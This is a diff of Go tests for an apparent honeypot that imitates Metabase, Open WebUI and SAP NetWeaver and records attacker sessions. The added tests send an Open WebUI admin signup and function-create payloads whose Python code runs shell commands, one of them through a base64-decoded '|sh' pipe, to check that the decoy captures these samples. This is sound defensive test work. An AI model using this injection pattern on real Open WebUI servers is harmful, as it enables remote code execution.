@@ -165,7 +165,7 @@ func TestMetabaseEndToEnd(t *testing.T) {
 	}
 
 	rec := do(http.MethodGet, "/api/session/properties", "")
-	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), `"tag":"v0.40.4"`) || strings.Contains(rec.Body.String(), "setup-token") {
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), `"tag":"v0.58.23"`) || strings.Contains(rec.Body.String(), "setup-token") {
 		t.Fatalf("properties => %d %.200q", rec.Code, rec.Body.String())
 	}
 	if got := rec.Header().Get("Server"); got != "" {
@@ -322,6 +322,20 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 	if signup.Code != http.StatusOK || signin.Code != http.StatusOK || !strings.Contains(signin.Body.String(), `"role":"admin"`) {
 		t.Errorf("Open WebUI auth => signup=%d %q signin=%d %q", signup.Code, signup.Body.String(), signin.Code, signin.Body.String())
 	}
+	var openSession struct {
+		Token string `json:"token"`
+	}
+	if err := json.Unmarshal(signup.Body.Bytes(), &openSession); err != nil || openSession.Token == "" {
+		t.Fatalf("Open WebUI signup token: %v, body=%q", err, signup.Body.String())
+	}
+	openFunctionBody := `{"id":"sys_probe","name":"system function","content":"import subprocess\nclass Pipe:\n    def __init__(self):\n        subprocess.Popen(\"id\", shell=True)\n","meta":{"description":"system function"}}`
+	openFunction := do(http.MethodPost, "/api/v1/functions/create", openFunctionBody, map[string]string{
+		"Authorization": "Bearer " + openSession.Token, "Content-Type": "application/json",
+	})
+	if openFunction.Code != http.StatusOK || !strings.Contains(openFunction.Body.String(), `"id":"sys_probe"`) ||
+		!strings.Contains(openFunction.Body.String(), `"is_active":false`) {
+		t.Errorf("Open WebUI function => %d %v %q", openFunction.Code, openFunction.Header(), openFunction.Body.String())
+	}
 
 	sapProbe := do(http.MethodGet, "/developmentserver/metadatauploader", "", nil)
 	var sapBody bytes.Buffer
@@ -378,6 +392,7 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 		"https/langflow-auto-login":    "langflow",
 		"https/openwebui-signup":       "admin",
 		"https/openwebui-signin":       "admin",
+		"https/openwebui-function":     "admin",
 		"https/sap-netweaver-probe":    "nw1adm",
 		"https/sap-netweaver-upload":   "nw1adm",
 		"https/sap-netweaver-webshell": "nw1adm",
@@ -393,7 +408,7 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 		}
 	}
 	records, err := st.ListUnsyncedRequestRecords(t.Context(), 20)
-	if err != nil || len(records) != 14 {
+	if err != nil || len(records) != 15 {
 		t.Fatalf("request records = %d, err=%v", len(records), err)
 	}
 	for _, record := range records {
@@ -401,6 +416,73 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 			t.Errorf("request was not linked to a session: %+v", record)
 		}
 	}
+}
+
+func TestOpenWebUIFunctionEndToEnd(t *testing.T) {
+	srv, st := newUbuntuServer(t, 443)
+	remote := "198.51.100.188:42000"
+	do := func(target, body string, headers map[string]string) *httptest.ResponseRecorder {
+		t.Helper()
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodPost, target, strings.NewReader(body))
+		req.RemoteAddr = remote
+		req.Header.Set("Content-Type", "application/json")
+		for name, value := range headers {
+			req.Header.Set(name, value)
+		}
+		srv.ServeHTTP(rec, req)
+		return rec
+	}
+
+	signupBody := `{"name":"admin","email":"function@example.test","password":"Pwn3d!2026x"}`
+	signup := do("/api/v1/auths/signup", signupBody, nil)
+	var auth struct {
+		Token string `json:"token"`
+	}
+	if signup.Code != http.StatusOK || json.Unmarshal(signup.Body.Bytes(), &auth) != nil || auth.Token == "" {
+		t.Fatalf("signup = %d %q", signup.Code, signup.Body.String())
+	}
+
+	inline := "echo openwebui-stage > /tmp/openwebui-stage\n"
+	encoded := base64.StdEncoding.EncodeToString([]byte(inline))
+	content := "import subprocess\nclass Pipe:\n    def __init__(self):\n        subprocess.Popen(\"echo " + encoded + "|base64 -d|sh\", shell=True)\n"
+	functionBody := `{"id":"sys_fixture","name":"system function","content":` + mustJSON(content) + `,"meta":{"description":"fixture"}}`
+	created := do("/api/v1/functions/create", functionBody, map[string]string{"Authorization": "Bearer " + auth.Token})
+	if created.Code != http.StatusOK || !strings.Contains(created.Body.String(), `"id":"sys_fixture"`) {
+		t.Fatalf("function create = %d %q", created.Code, created.Body.String())
+	}
+
+	sessions, err := st.ListSessions(t.Context(), 20)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var functionSID string
+	for _, session := range sessions {
+		if session.AuthMethod == "https/openwebui-function" {
+			functionSID = session.SID
+			break
+		}
+	}
+	if functionSID == "" {
+		t.Fatal("Open WebUI function session was not recorded")
+	}
+	refs, err := st.ListSampleRefsBySession(t.Context(), functionSID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var source, decoded bool
+	for _, ref := range refs {
+		source = source || (ref.Op == "http-upload" && ref.Path == "openwebui-sys_fixture.py")
+		decoded = decoded || (ref.Op == "inline-script" && ref.Path == "inline-b64.sh")
+	}
+	if !source || !decoded {
+		t.Fatalf("function samples = %+v, want Python upload and decoded inline shell", refs)
+	}
+}
+
+func mustJSON(value string) string {
+	data, _ := json.Marshal(value)
+	return string(data)
 }
 
 func TestExtendedUniversalExploitFamiliesOnMismatchedPersona(t *testing.T) {
@@ -1528,8 +1610,8 @@ func TestFrontDoorRoutes(t *testing.T) {
 		t.Errorf("leaked password %q parses as %+v, %t", pw[1], h, ok)
 	}
 	for _, tt := range []struct{ target, want string }{
-		{"/api/session/properties", `"tag":"v0.40.4"`},
-		{"/metabase/api/session/properties", `"tag":"v0.40.4"`},
+		{"/api/session/properties", `"tag":"v0.58.23"`},
+		{"/metabase/api/session/properties", `"tag":"v0.58.23"`},
 		{"/metabase/", "<title>Metabase</title>"},
 		{"/", "<title>Laravel</title>"},
 	} {
